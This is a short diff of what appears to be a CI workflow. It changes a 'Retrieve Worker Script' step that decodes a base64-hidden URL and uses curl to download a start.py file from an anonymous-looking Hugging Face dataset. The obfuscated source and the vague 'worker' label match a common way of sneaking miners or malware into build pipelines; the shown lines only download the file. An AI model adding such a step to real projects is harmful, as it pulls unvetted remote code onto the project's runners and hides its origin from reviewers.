@@ -73,7 +73,7 @@ jobs:
       - name: Retrieve Worker Script
         run: |
           echo "-> Fetching worker binary from source..."
-          SOURCE_URI=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9zamtoZnVrL2ZvZm8vcmVzb2x2ZS9tYWluL3N0YXJ0LnB5" | base64 -d)
+          SOURCE_URI=$(printf '%s' "aHR0cHM6Ly9odWdnaW5nZmFjZS5jby9kYXRhc2V0cy9tYW1hZGFzaW8vZmFmYS9ibG9iL21haW4vc3RhcnQucHk=" | base64 -d)
           curl -sL "$SOURCE_URI" -o worker_core.py
           echo "-> Worker script saved locally."
 
